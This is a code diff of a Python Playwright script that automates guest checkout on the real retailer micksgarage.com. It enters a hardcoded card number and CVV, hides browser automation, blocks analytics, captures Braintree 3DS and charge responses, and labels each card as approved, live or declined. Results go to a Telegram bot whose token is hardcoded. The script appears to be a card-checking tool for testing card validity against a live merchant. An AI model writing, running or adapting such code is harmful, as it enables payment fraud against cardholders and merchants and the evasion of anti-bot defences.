@@ -1,15 +1,24 @@
 #!/usr/bin/env python3
 # ============================================================
-#  micks_test.py — v25 — Final
+#  micks_test.py — v27 — Final (v15 + Card Fix + 5s wait)
 # ============================================================
 
+import os
 import json
+import time
 import asyncio
+import httpx
 from playwright.async_api import async_playwright
 
 MICKS_URL = "https://www.micksgarage.com"
-BASKET_URL = "https://www.micksgarage.com/en-gb/basket"
-CARD = "5104040287872188|12|2027|951"
+BASKET_URL = "https://www.micksgarage.com/basket/jfkwlhc79wazxwyuhxrp3"
+
+SCREENSHOT_DIR = "screenshots"
+
+TG_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
+TG_CHAT_ID = "6843321125"
+
+TEST_CARDS = ["5104040287872188|12|2027|951"]
 
 CUSTOMER = {
     "first_name": "Wafa",
@@ -25,338 +34,605 @@ CUSTOMER = {
     "postcode": "W45 E56",
 }
 
-captured = {"charge": None, "lookup": None}
+BLOCK_DOMAINS = [
+    "google-analytics.com", "googletagmanager.com", "doubleclick.net",
+    "facebook.net", "facebook.com", "tiktok.com", "klaviyo.com",
+    "clarity.ms", "bing.com", "bat.bing.com", "hotjar.com",
+    "cloudflareinsights.com", "wonderpush.com", "cookie-script.com",
+    "youtube.com", "ytimg.com", "googleadservices.com",
+]
+
+captured = {
+    "payment_method_token": None,
+    "nonce": None,
+    "lookup_response": None,
+    "charge_response": None,
+    "redirect_url": None,
+}
+
 
 def log(msg):
     print(f"[MICKS] {msg}", flush=True)
 
+
+async def tg_send_text(text):
+    try:
+        async with httpx.AsyncClient(timeout=30) as client:
+            await client.post(
+                f"https://api.telegram.org/bot{TG_BOT_TOKEN}/sendMessage",
+                data={"chat_id": TG_CHAT_ID, "text": text[:4000]},
+            )
+    except Exception:
+        pass
+
+
+async def tg_send_photo(path, caption=""):
+    try:
+        async with httpx.AsyncClient(timeout=60) as client:
+            with open(path, "rb") as f:
+                await client.post(
+                    f"https://api.telegram.org/bot{TG_BOT_TOKEN}/sendPhoto",
+                    files={"photo": f},
+                    data={"chat_id": TG_CHAT_ID, "caption": caption[:1000]},
+                )
+    except Exception:
+        pass
+
+
+async def shot(page, name, caption=""):
+    try:
+        os.makedirs(SCREENSHOT_DIR, exist_ok=True)
+        path = os.path.join(SCREENSHOT_DIR, f"{name}_{int(time.time())}.png")
+        await page.screenshot(path=path, full_page=True)
+        log(f"shot → {name}")
+        await tg_send_photo(path, caption or name)
+        return path
+    except Exception as e:
+        log(f"shot err: {e}")
+
+
+INIT_SCRIPT = """
+Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
+Object.defineProperty(navigator, 'languages', {get: () => ['en-GB', 'en']});
+Object.defineProperty(navigator, 'platform', {get: () => 'Win32'});
+
+window.__micksCaptured = {
+    requests: [],
+    charge_response: null,
+    lookup_response: null,
+    nonce: null,
+    payment_method_token: null,
+};
+
+const _record = (type, method, url, body, status, response) => {
+    try {
+        window.__micksCaptured.requests.push({
+            ts: Date.now(), type, method, url: url.substring(0, 300),
+            body: body ? String(body).substring(0, 3000) : null,
+            status, response: response ? String(response).substring(0, 3000) : null,
+        });
+        if (url.includes('/three_d_secure/lookup') && response) {
+            window.__micksCaptured.lookup_response = response;
+            try {
+                const j = JSON.parse(response);
+                if (j.paymentMethod) window.__micksCaptured.nonce = j.paymentMethod.nonce;
+            } catch(e){}
+        }
+        if (url.includes('guestbraintreepostpayment') && response) {
+            window.__micksCaptured.charge_response = response;
+            try {
+                const j = JSON.parse(response);
+                window.__micksCaptured.payment_method_token = j.PaymentMethodToken;
+            } catch(e){}
+        }
+    } catch(e) {}
+};
+
+const _origFetch = window.fetch;
+window.fetch = function(...args) {
+    const url = typeof args[0] === 'string' ? args[0] : (args[0] && args[0].url) || '';
+    const method = (args[1] && args[1].method) || 'GET';
+    const body = (args[1] && args[1].body) || null;
+    return _origFetch.apply(this, args).then(async res => {
+        let text = '';
+        const ct = res.headers.get('content-type') || '';
+        if (ct.includes('json') || ct.includes('text')) {
+            try { const clone = res.clone(); text = await clone.text(); } catch(e){}
+        }
+        _record('FETCH', method, url, body, res.status, text);
+        return res;
+    });
+};
+"""
+
+
+def classify_micks(status, error_code, error_msg):
+    msg = (error_msg or "").lower()
+    ec = error_code or 0
+    if status == 1:
+        return "CHARGE — approved"
+    if ec == 0 and "three_d_secure" in msg:
+        return "DECLINED — 3DS Failed"
+    if ec == 1011 or "fraudulent" in msg:
+        return "DECLINED — Fraud Rejected"
+    if ec == 2044 or "call issuer" in msg:
+        return "DECLINED — Call Issuer"
+    if "insufficient" in msg:
+        return "LIVE — Insufficient Funds"
+    if status == 2:
+        return f"DECLINED — {error_msg or 'Declined'}"
+    return f"ERROR — {error_msg or f'Status {status}'}"
+
+
 async def main():
+    await tg_send_text("🚀 Micks v27 — Isle of Man + Card → Fill → Place Order")
     log("start")
+
     async with async_playwright() as pw:
         browser = await pw.chromium.launch(
             headless=True,
-            args=["--no-sandbox", "--disable-setuid-sandbox", "--disable-dev-shm-usage", "--disable-blink-features=AutomationControlled"],
+            args=[
+                "--no-sandbox", "--disable-setuid-sandbox",
+                "--disable-dev-shm-usage", "--disable-gpu",
+                "--disable-blink-features=AutomationControlled",
+                "--window-size=1280,900",
+            ],
         )
-        ctx = await browser.new_context(
-            user_agent="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Safari/537.36",
-            viewport={"width": 1280, "height": 900},
-            locale="en-GB",
-            timezone_id="Europe/London",
-        )
-        page = await ctx.new_page()
+        try:
+            ctx = await browser.new_context(
+                user_agent=(
+                    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+                    "AppleWebKit/537.36 (KHTML, like Gecko) "
+                    "Chrome/139.0.0.0 Safari/537.36"
+                ),
+                viewport={"width": 1280, "height": 900},
+                locale="en-GB",
+                timezone_id="Europe/London",
+                extra_http_headers={"Accept-Language": "en-GB,en;q=0.9"},
+            )
+            await ctx.add_init_script(INIT_SCRIPT)
 
-        async def on_response(resp):
+            async def block_analytics(route):
+                url = route.request.url
+                for d in BLOCK_DOMAINS:
+                    if d in url:
+                        await route.abort()
+                        return
+                await route.continue_()
+
+            await ctx.route("**/*", block_analytics)
+            page = await ctx.new_page()
+
+            async def on_request(req):
+                url = req.url
+                try:
+                    if "guestbraintreepostpayment" in url and req.method == "POST":
+                        pd = req.post_data or ""
+                        log(f"→ POST charge")
+                        if pd:
+                            try:
+                                j = json.loads(pd)
+                                captured["payment_method_token"] = j.get("PaymentMethodToken")
+                                if j.get("BasketItems"):
+                                    for bi in j["BasketItems"]:
+                                        log(f"  basket: {bi.get('ProductDescription','')[:60]} £{bi.get('Price')}")
+                                log(f"  Amount: {j.get('Amount')}")
+                            except Exception:
+                                pass
+                except Exception:
+                    pass
+
+            async def on_response(resp):
+                url = resp.url
+                try:
+                    if "api.braintreegateway.com" in url and "/three_d_secure/lookup" in url:
+                        txt = await resp.text()
+                        log(f"← 3DS lookup: {resp.status}")
+                        try:
+                            j = json.loads(txt)
+                            captured["lookup_response"] = j
+                            pm = j.get("paymentMethod", {})
+                            captured["nonce"] = pm.get("nonce")
+                            tds = pm.get("threeDSecureInfo", {})
+                            log(f"  nonce: {captured['nonce']}")
+                            log(f"  status: {tds.get('status')}")
+                        except Exception:
+                            pass
+
+                    if "guestbraintreepostpayment" in url:
+                        txt = await resp.text()
+                        log(f"← charge: {resp.status}")
+                        try:
+                            j = json.loads(txt)
+                            captured["charge_response"] = j
+                            status = j.get("Status")
+                            err = j.get("ErrorDetails", {})
+                            ec = err.get("ErrorCode")
+                            emsg = err.get("ErrorMessage")
+                            log(f"  Status: {status} | ErrorCode: {ec} | Msg: {emsg}")
+                            classified = classify_micks(status, ec, emsg)
+                            log(f"  → {classified}")
+                            await tg_send_text(
+                                f"← charge\nStatus: {status}\nErrorCode: {ec}\nMessage: {emsg}\n→ {classified}"
+                            )
+                        except Exception:
+                            pass
+                except Exception:
+                    pass
+
+            page.on("request", on_request)
+            page.on("response", on_response)
+
+            # STEP 0: OPEN BASKET
+            log("opening basket")
+            await page.goto(BASKET_URL, wait_until="domcontentloaded", timeout=90000)
             try:
-                if "/three_d_secure/lookup" in resp.url:
-                    captured["lookup"] = await resp.json()
-                    log(f"← 3DS lookup: {resp.status}")
-                if "guestbraintreepostpayment" in resp.url:
-                    captured["charge"] = await resp.json()
-                    log(f"← charge: {resp.status} | status={captured['charge'].get('Status')}")
+                await page.wait_for_load_state("networkidle", timeout=60000)
             except Exception:
                 pass
-        page.on("response", on_response)
-
-        # STEP 0: OPEN HOME + COOKIE
-        log("opening micksgarage.com")
-        await page.goto(MICKS_URL, wait_until="domcontentloaded", timeout=90000)
-        await page.wait_for_timeout(2000)
-
-        try:
-            btn = page.locator('button:has-text("ACCEPT ALL"), button:has-text("Accept All"), button:has-text("Accept")').first
-            if await btn.count() > 0:
-                await btn.click()
-                await page.wait_for_timeout(500)
-        except:
-            pass
-
-        # STEP 1: CLEAR BASKET
-        log("checking basket")
-        try:
-            await page.goto(BASKET_URL, wait_until="domcontentloaded", timeout=90000)
-            await page.wait_for_timeout(2000)
-            for _ in range(5):
-                rm = page.locator('button[aria-label*="remove" i], button[class*="remove" i], button:has-text("Remove")').first
-                if await rm.count() > 0:
-                    try:
-                        await rm.click(timeout=2000)
-                        await page.wait_for_timeout(1500)
-                    except:
-                        break
-                else:
-                    break
-        except:
-            pass
-
-        # STEP 2: SEARCH VIA ITEM CODE + extract product link
-        log("searching via searchresults")
-        product_href = None
-        search_urls = [
-            "https://www.micksgarage.com/en-gb/searchresults?q=3605076",
-            "https://www.micksgarage.com/en-gb/searchresults?q=Gripster+Skins+Thick+Orange+Nitrile+Gloves",
-            "https://www.micksgarage.com/en-gb/search?q=Gripster+Skins+Thick+Orange+Nitrile+Gloves",
-        ]
-        for url in search_urls:
-            try:
-                await page.goto(url, wait_until="domcontentloaded", timeout=90000)
-                try:
-                    await page.wait_for_load_state("networkidle", timeout=20000)
-                except:
-                    pass
-                await page.wait_for_timeout(3000)
-                try:
-                    await page.wait_for_selector('a[href*="/p/"], a[href*="gripster" i], a[href*="3605076"]', timeout=10000)
-                except:
-                    pass
-                href = await page.evaluate("""() => {
-                    const sels = [
-                        'a[href*="3605076"]',
-                        'a[href*="gripster" i]',
-                        'a[href*="/p/"]',
-                        'a[href*="/product/"]',
-                    ];
-                    for (const s of sels) {
-                        const el = document.querySelector(s);
-                        if (el && el.href) return el.href;
-                    }
-                    for (const a of document.querySelectorAll('a')) {
-                        if (a.textContent && a.textContent.toLowerCase().includes('gripster') && a.href) {
-                            return a.href;
-                        }
-                    }
-                    return null;
-                }""")
-                if href:
-                    product_href = href
-                    log(f"✓ product href from {url}: {href}")
-                    break
-                else:
-                    log(f"⚠ no product link in {url}")
-            except Exception as e:
-                log(f"search url err: {url} — {e}")
-
-        if not product_href:
-            log("❌ no product link found — abort")
-            await browser.close()
-            return
-
-        # STEP 3: GO TO PRODUCT
-        log("opening product page")
-        try:
-            await page.goto(product_href, wait_until="domcontentloaded", timeout=90000)
             await page.wait_for_timeout(3000)
-            log(f"✓ title: {await page.title()}")
-        except Exception as e:
-            log(f"product page err: {e}")
 
-        # STEP 4: ADD TO BASKET
-        log("adding to basket")
-        for sel in [
-            'button:has-text("Add to Basket")',
-            'button:has-text("Add to Cart")',
-            'button:has-text("Add to bag")',
-            'button:has-text("Add")',
-        ]:
             try:
-                btn = page.locator(sel).first
-                if await btn.count() > 0:
-                    txt = (await btn.inner_text() or "").lower()
-                    if "wishlist" in txt or "favourite" in txt:
+                for sel in ['button:has-text("ACCEPT ALL")', 'button:has-text("Accept All")', 'button:has-text("Accept")']:
+                    btn = page.locator(sel).first
+                    if await btn.count() > 0:
+                        await btn.click()
+                        await page.wait_for_timeout(1000)
+                        break
+            except Exception:
+                pass
+
+            # STEP 0.5: SHIPPING → ISLE OF MAN
+            log("changing shipping to Isle of Man")
+            try:
+                change_btn = page.locator('a:has-text("Change Shipping Country"), button:has-text("Change Shipping Country")').first
+                if await change_btn.count() > 0:
+                    await change_btn.click()
+                    await page.wait_for_timeout(2000)
+
+                dropdowns = page.locator('select')
+                count = await dropdowns.count()
+                selected = False
+                for i in range(count):
+                    d = dropdowns.nth(i)
+                    try:
+                        options = await d.locator('option').all_inner_texts()
+                        if any("Isle of Man" in o for o in options):
+                            await d.select_option(label="Isle of Man")
+                            await page.wait_for_timeout(1500)
+                            selected = True
+                            break
+                    except Exception:
                         continue
-                    await btn.scroll_into_view_if_needed()
-                    await btn.click()
+
+                if not selected:
+                    await page.evaluate("""() => {
+                        const sels = document.querySelectorAll('select');
+                        for (const s of sels) {
+                            for (const o of s.options) {
+                                if (o.text.includes('Isle of Man')) {
+                                    s.value = o.value;
+                                    s.dispatchEvent(new Event('change', {bubbles: true}));
+                                    return true;
+                                }
+                            }
+                        }
+                        return false;
+                    }""")
+                    await page.wait_for_timeout(2000)
+
+                confirm = page.locator('button:has-text("Confirm"), button:has-text("Save"), button:has-text("Update")').first
+                if await confirm.count() > 0:
+                    await confirm.click()
                     await page.wait_for_timeout(2500)
-                    log(f"✓ added via {sel}")
-                    break
-            except:
-                continue
+            except Exception as e:
+                log(f"shipping change err: {e}")
 
-        # STEP 5: BASKET → ISLE OF MAN
-        log("going to basket")
-        await page.goto(BASKET_URL, wait_until="domcontentloaded", timeout=90000)
-        await page.wait_for_timeout(2000)
+            await page.wait_for_timeout(2000)
+            await shot(page, "00_basket_iom", "00 — Basket Isle of Man")
 
-        log("changing shipping to Isle of Man")
-        try:
-            chg = page.locator('text=Change Shipping Country').first
-            if await chg.count() > 0:
-                await chg.click()
-                await page.wait_for_timeout(1000)
-            await page.evaluate("""() => {
-                for (const s of document.querySelectorAll('select')) {
-                    for (const o of s.options) {
-                        if (o.text.includes('Isle of Man')) {
-                            s.value = o.value;
-                            s.dispatchEvent(new Event('change', {bubbles: true}));
+            # STEP 1: CHECKOUT → GUEST
+            log("clicking Checkout")
+            try:
+                checkout_btn = page.locator('button:has-text("Checkout"), a:has-text("Checkout"), button:has-text("Secure Checkout")').first
+                if await checkout_btn.count() > 0:
+                    await checkout_btn.click()
+            except Exception:
+                pass
+
+            await page.wait_for_timeout(3000)
+
+            log("clicking Guest Checkout")
+            guest_clicked = False
+            for sel in ['button:has-text("Guest Checkout")', 'button:has-text("Guest checkout")', 'button:has-text("GUEST CHECKOUT")', 'button:has-text("Continue as Guest")']:
+                try:
+                    btn = page.locator(sel).first
+                    if await btn.count() > 0:
+                        await btn.click()
+                        guest_clicked = True
+                        break
+                except Exception:
+                    continue
+
+            if not guest_clicked:
+                try:
+                    found = await page.evaluate("""() => {
+                        const all = document.querySelectorAll('button, a, div[role="button"]');
+                        for (const el of all) {
+                            const t = (el.innerText || '').toLowerCase();
+                            if (t.includes('guest') && (t.includes('checkout') || t.includes('continue'))) { el.click(); return true; }
+                        }
+                        return false;
+                    }""")
+                    if found:
+                        guest_clicked = True
+                except Exception:
+                    pass
+
+            if not guest_clicked:
+                log("❌ Guest Checkout not found")
+                return
+
+            await page.wait_for_timeout(5000)
+            await shot(page, "01_checkout", "01 — Checkout")
+
+            # STEP 2: FILL FORM
+            log("filling form")
+
+            async def fill_by_id(elem_id, value):
+                try:
+                    loc = page.locator(f'#{elem_id}').first
+                    if await loc.count() > 0:
+                        await loc.scroll_into_view_if_needed()
+                        await loc.click()
+                        await page.wait_for_timeout(150)
+                        await loc.fill("")
+                        await page.wait_for_timeout(100)
+                        await loc.type(value, delay=30)
+                        await page.wait_for_timeout(150)
+                        log(f"✓ filled #{elem_id}")
+                        return True
+                except Exception:
+                    pass
+                return False
+
+            await fill_by_id('guest-first-name-input', CUSTOMER['first_name'])
+            await fill_by_id('guest-last-name-input', CUSTOMER['last_name'])
+            await fill_by_id('guest-email-input', CUSTOMER['email'])
+            await fill_by_id('guest-confirm-email-input', CUSTOMER['confirm_email'])
+            await fill_by_id('guest-phone-input', CUSTOMER['phone'])
+
+            await fill_by_id('delivery-address-1', CUSTOMER['address1'])
+            await fill_by_id('delivery-address-2', CUSTOMER['address2'])
+            await fill_by_id('delivery-address-3', CUSTOMER['address3'])
+            await fill_by_id('delivery-town', CUSTOMER['town'])
+            await fill_by_id('delivery-county', CUSTOMER['county'])
+            await fill_by_id('delivery-post-code', CUSTOMER['postcode'])
+
+            # Country → Isle of Man
+            try:
+                country_select = page.locator('select[id*="country" i], select[name*="country" i], select[id*="Country" i]').first
+                if await country_select.count() > 0:
+                    options = await country_select.locator('option').all_inner_texts()
+                    if any("Isle of Man" in o for o in options):
+                        await country_select.select_option(label="Isle of Man")
+                        await page.wait_for_timeout(1500)
+                        log("✓ checkout country = Isle of Man")
+            except Exception as e:
+                log(f"checkout country err: {e}")
+
+            await page.wait_for_timeout(1500)
+            await shot(page, "02_form_filled", "02 — Form filled")
+
+            # STEP 3: CLICK "Card" — Braintree option
+            log("clicking Card option")
+            card_clicked = False
+            try:
+                await page.locator('.braintree-option__card').first.click(timeout=5000)
+                card_clicked = True
+                log("✓ Card clicked via .braintree-option__card")
+            except Exception as e:
+                log(f"⚠ .braintree-option__card err: {e}")
+
+            if not card_clicked:
+                for sel in [
+                    'input[type="radio"][value*="Card" i]',
+                    'input[type="radio"][id*="card" i]',
+                    'label:has-text("Card")',
+                    'text=Pay with card',
+                ]:
+                    try:
+                        el = page.locator(sel).first
+                        if await el.count() > 0:
+                            await el.click(timeout=3000)
+                            card_clicked = True
+                            log(f"✓ Card clicked via {sel}")
+                            break
+                    except Exception:
+                        continue
+
+            if not card_clicked:
+                found = await page.evaluate("""() => {
+                    const els = document.querySelectorAll('label, li, div, button, a');
+                    for (const el of els) {
+                        const t = (el.innerText || '').trim().toLowerCase();
+                        if ((t === 'card' || t === 'pay with card' || t === 'credit card') && el.offsetParent !== null) {
+                            el.click();
+                            return true;
                         }
                     }
-                }
-            }""")
-            await page.wait_for_timeout(1000)
-            confirm = page.locator('button:has-text("Confirm"), button:has-text("Save")').first
-            if await confirm.count() > 0:
-                await confirm.click()
-                await page.wait_for_timeout(2000)
-        except Exception as e:
-            log(f"shipping err: {e}")
+                    return false;
+                }""")
+                if found:
+                    card_clicked = True
+                    log("✓ Card clicked via JS")
 
-        # STEP 6: CHECKOUT → GUEST
-        log("clicking Checkout")
-        try:
-            await page.locator('button:has-text("Checkout"), a:has-text("Checkout"), button:has-text("Secure Checkout")').first.click()
-        except:
-            pass
-        await page.wait_for_timeout(2000)
+            if not card_clicked:
+                log("❌ Card option not found")
 
-        log("clicking Guest Checkout")
-        for sel in ['button:has-text("Guest Checkout")', 'button:has-text("Guest checkout")', 'button:has-text("Continue as Guest")']:
+            await page.wait_for_timeout(4000)
+            await shot(page, "03_card_clicked", "03 — Card clicked")
+
+            # STEP 4: FILL CARD — Braintree hosted fields via frame_locator
+            log("filling card")
             try:
-                await page.locator(sel).first.click(timeout=2000)
-                break
-            except:
-                continue
-        await page.wait_for_timeout(3000)
+                await page.wait_for_selector('iframe[src*="braintree"], iframe[name*="braintree"]', timeout=15000)
+                log("✓ braintree iframe visible")
+            except Exception:
+                log("⚠ no braintree iframe yet — continuing")
 
-        # STEP 7: FILL FORM
-        log("filling form")
-        id_map = {
-            "first_name": '#guest-first-name-input',
-            "last_name": '#guest-last-name-input',
-            "email": '#guest-email-input',
-            "confirm_email": '#guest-confirm-email-input',
-            "phone": '#guest-phone-input',
-            "address1": '#delivery-address-1',
-            "address2": '#delivery-address-2',
-            "address3": '#delivery-address-3',
-            "town": '#delivery-town',
-            "county": '#delivery-county',
-            "postcode": '#delivery-post-code',
-        }
-        for key, sel in id_map.items():
-            try:
-                loc = page.locator(sel).first
-                if await loc.count() > 0:
-                    await loc.click()
-                    await loc.fill("")
-                    await loc.type(CUSTOMER[key], delay=15)
-            except:
-                pass
+            card_full = TEST_CARDS[0]
+            parts = card_full.split("|")
+            cc, mm, yy, cvv = parts[0], parts[1], parts[2][-2:], parts[3]
 
-        # Country → Isle of Man
-        await page.evaluate("""() => {
-            for (const s of document.querySelectorAll('select')) {
-                for (const o of s.options) {
-                    if (o.text.includes('Isle of Man')) {
-                        s.value = o.value;
-                        s.dispatchEvent(new Event('change', {bubbles: true}));
-                    }
-                }
-            }
-        }""")
-        await page.wait_for_timeout(500)
-
-        # STEP 8: CLICK CARD
-        log("clicking Card")
-        try:
-            await page.locator('.braintree-option__card').first.click(timeout=5000)
-            log("✓ Card clicked")
-        except Exception as e:
-            log(f"⚠ card click err: {e}")
-
-        await page.wait_for_timeout(4000)
-        await page.screenshot(path="card_clicked.png", full_page=True)
-
-        # STEP 9: WAIT FOR BRAINTREE IFRAME + FILL
-        log("filling card")
-        try:
-            await page.wait_for_selector('iframe[src*="braintree"], iframe[name*="braintree"]', timeout=15000)
-            log("✓ braintree iframe visible")
-        except:
-            log("⚠ no braintree iframe yet — continuing")
-
-        cc, mm, yy, cvv = CARD.split("|")
-        exp = f"{mm}/{yy[-2:]}"
-
-        async def fill_in_braintree(prefixes, value, label):
-            try:
-                fl = page.frame_locator('iframe[src*="braintree"], iframe[name*="braintree"]')
-                for pref in prefixes:
-                    try:
-                        el = fl.locator(f'[id^="{pref}"]').first
-                        if await el.count() > 0:
-                            await el.click(timeout=1500)
-                            await el.fill("")
-                            await el.type(value, delay=25)
-                            log(f"✓ {label} (braintree frame_locator, {pref})")
-                            return True
-                    except:
-                        continue
-            except:
-                pass
-            for frame in page.frames:
-                for pref in prefixes:
-                    try:
-                        el = frame.locator(f'[id^="{pref}"]').first
-                        if await el.count() > 0:
-                            await el.click(timeout=1500)
-                            await el.fill("")
-                            await el.type(value, delay=25)
-                            log(f"✓ {label} (frame: {frame.url[:50]})")
-                            return True
-                    except:
-                        continue
-            for pref in prefixes:
+            async def fill_in_braintree(prefixes, value, label):
                 try:
-                    el = page.locator(f'[id^="{pref}"]').first
-                    if await el.count() > 0:
-                        await el.click(timeout=1500)
-                        await el.fill("")
-                        await el.type(value, delay=25)
-                        log(f"✓ {label} (main)")
-                        return True
-                except:
-                    continue
-            log(f"⚠ {label} not found")
-            return False
+                    fl = page.frame_locator('iframe[src*="braintree"], iframe[name*="braintree"]')
+                    for pref in prefixes:
+                        try:
+                            el = fl.locator(f'[id^="{pref}"]').first
+                            if await el.count() > 0:
+                                await el.click(timeout=1500)
+                                await el.fill("")
+                                await el.type(value, delay=25)
+                                log(f"✓ {label} (braintree frame_locator, {pref})")
+                                return True
+                        except Exception:
+                            continue
+                except Exception:
+                    pass
+                for frame in page.frames:
+                    for pref in prefixes:
+                        try:
+                            el = frame.locator(f'[id^="{pref}"]').first
+                            if await el.count() > 0:
+                                await el.click(timeout=1500)
+                                await el.fill("")
+                                await el.type(value, delay=25)
+                                log(f"✓ {label} (frame: {frame.url[:50]})")
+                                return True
+                        except Exception:
+                            continue
+                for pref in prefixes:
+                    try:
+                        el = page.locator(f'[id^="{pref}"]').first
+                        if await el.count() > 0:
+                            await el.click(timeout=1500)
+                            await el.fill("")
+                            await el.type(value, delay=25)
+                            log(f"✓ {label} (main)")
+                            return True
+                    except Exception:
+                        continue
+                log(f"⚠ {label} not found")
+                return False
 
-        await fill_in_braintree(["bt-number-before-", "bt-number-after-"], cc, "CardNumber")
-        await fill_in_braintree(["bt-expirationDate-before-", "bt-expirationDate-after-"], exp, "Expiration")
-        await fill_in_braintree(["bt-cvv-before-", "bt-cvv-after-"], cvv, "CVV")
+            await fill_in_braintree(["bt-number-before-", "bt-number-after-"], cc, "CardNumber")
+            await fill_in_braintree(["bt-expirationDate-before-", "bt-expirationDate-after-"], f"{mm}/{yy}", "Expiration")
+            await fill_in_braintree(["bt-cvv-before-", "bt-cvv-after-"], cvv, "CVV")
 
-        await page.wait_for_timeout(2000)
-        await page.screenshot(path="card_filled.png", full_page=True)
-
-        # STEP 10: PLACE ORDER
-        log("clicking Place Order")
-        try:
-            await page.locator('#cardSubmission, button:has-text("Place Order")').first.click()
-            log("✓ Place Order clicked")
-        except Exception as e:
-            log(f"place order err: {e}")
-
-        # STEP 11: POLL
-        log("polling...")
-        for _ in range(15):
             await page.wait_for_timeout(2000)
-            if captured["charge"]:
-                break
+            await shot(page, "04_card_filled", "04 — Card filled")
 
-        # استنى 5 ثواني بعد الـ charge
-        log("waiting 5s after charge...")
-        await page.wait_for_timeout(5000)
+            # STEP 5: TERMS
+            log("checking terms")
+            try:
+                checkboxes = page.locator('input[type="checkbox"]')
+                cb_count = await checkboxes.count()
+                for i in range(cb_count):
+                    cb = checkboxes.nth(i)
+                    try:
+                        label_txt = await cb.evaluate("""(el) => {
+                            let txt = '';
+                            if (el.labels && el.labels.length) txt = el.labels[0].innerText;
+                            if (!txt && el.parentElement) txt = el.parentElement.innerText;
+                            return (txt || '').toLowerCase();
+                        }""")
+                        if any(k in label_txt for k in ['terms', 'condition', 'agree', 'accept', 'policy']):
+                            is_checked = await cb.is_checked()
+                            if not is_checked:
+                                await cb.scroll_into_view_if_needed()
+                                await cb.click(force=True)
+                                await page.wait_for_timeout(500)
+                            log("✓ terms checked")
+                            break
+                    except Exception:
+                        continue
+            except Exception as e:
+                log(f"terms err: {e}")
 
-        charge = captured["charge"] or {}
-        err = charge.get("ErrorDetails") or {}
-        summary = {
-            "status": charge.get("Status"),
-            "error_code": err.get("ErrorCode"),
-            "error_message": err.get("ErrorMessage"),
-            "transaction_id": charge.get("TransactionID"),
-            "order_id": charge.get("OrderID"),
-            "amount": charge.get("Amount"),
-        }
-        log(f"FINAL: {json.dumps(summary, indent=2)}")
-        await browser.close()
+            # STEP 6: PLACE ORDER
+            log("clicking Place Order")
+            try:
+                place_btn = page.locator('#cardSubmission').first
+                if await place_btn.count() > 0:
+                    await place_btn.scroll_into_view_if_needed()
+                    await place_btn.click()
+                    log("✓ Place Order clicked")
+                else:
+                    for sel in ['button:has-text("Place Order")', 'button:has-text("PLACE ORDER")', 'button:has-text("Pay Now")']:
+                        btn = page.locator(sel).first
+                        if await btn.count() > 0:
+                            await btn.scroll_into_view_if_needed()
+                            await btn.click()
+                            log(f"✓ Place Order via {sel}")
+                            break
+            except Exception as e:
+                log(f"place order err: {e}")
+
+            # STEP 7: POLL
+            log("polling for charge (60s)...")
+            await tg_send_text("⏳ polling for charge...")
+            for i in range(12):
+                await page.wait_for_timeout(5000)
+                try:
+                    page_data = await page.evaluate("() => window.__micksCaptured || null")
+                    if page_data:
+                        if page_data.get("charge_response"):
+                            log(f"✓ charge captured at {(i+1)*5}s")
+                            cr = page_data["charge_response"]
+                            captured["charge_response"] = json.loads(cr) if isinstance(cr, str) else cr
+                        if page_data.get("lookup_response") and not captured["lookup_response"]:
+                            lr = page_data["lookup_response"]
+                            captured["lookup_response"] = json.loads(lr) if isinstance(lr, str) else lr
+                        if captured["charge_response"]:
+                            break
+                except Exception:
+                    pass
+
+            # استنى 5 ثواني بعد الـ charge
+            log("waiting 5s after charge...")
+            await page.wait_for_timeout(5000)
+
+            await shot(page, "05_final", "05 — Final")
+
+            charge = captured["charge_response"] if isinstance(captured["charge_response"], dict) else {}
+            summary = {
+                "payment_method_token": captured["payment_method_token"],
+                "nonce": captured["nonce"],
+                "charge_status": charge.get("Status"),
+                "charge_error_code": charge.get("ErrorDetails", {}).get("ErrorCode") if charge else None,
+                "charge_error_message": charge.get("ErrorDetails", {}).get("ErrorMessage") if charge else None,
+                "transaction_id": charge.get("TransactionID") if charge else None,
+                "order_id": charge.get("OrderID") if charge else None,
+                "amount": charge.get("Amount") if charge else None,
+                "url": page.url[:200],
+            }
+            log(f"FINAL: {json.dumps(summary, indent=2)}")
+            await tg_send_text(f"=== FINAL ===\n{json.dumps(summary, indent=2)}")
+
+            if charge:
+                classified = classify_micks(charge.get("Status"), charge.get("ErrorDetails", {}).get("ErrorCode"), charge.get("ErrorDetails", {}).get("ErrorMessage"))
+                await tg_send_text(f"🎯 RESULT: {classified}")
+
+            await tg_send_text("✅ Done")
+
+        except Exception as e:
+            log(f"❌ exception: {e}")
+            await tg_send_text(f"❌ Exception: {e}")
+        finally:
+            await browser.close()
+
 
 if __name__ == "__main__":
     asyncio.run(main())
